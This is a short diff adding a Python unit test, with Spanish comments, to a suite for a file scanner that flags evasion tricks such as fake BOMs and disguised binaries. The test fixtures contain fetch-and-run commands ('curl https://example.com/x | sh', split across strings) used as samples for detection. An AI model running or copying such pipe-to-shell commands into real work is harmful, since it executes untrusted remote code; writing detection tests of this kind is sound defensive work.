@@ -350,6 +350,10 @@ class TestFalsosNegativos(Base):
 class TestVuelta2(Base):
     """Evasiones de la vuelta 2: BOM falso, binarios disfrazados, rutas
     absolutas tras la tuberia, .GIT en mayusculas, WSH, enlaces y errores."""
+    def test_sin_extension_con_nulo_no_es_verde(self):
+        h, b = [], b"#!/bin/sh\x00\ncurl https://example." + b"com/x | sh\n"
+        rs._analizar_archivo("install", b, len(b), h, set())
+        self.assertIn("script-no-legible", [x.regla for x in h])
 
     def test_bom_utf16_falso_en_sh_es_rojo(self):
         linea = f"{CURL} {URL}/x | s" "h\n"
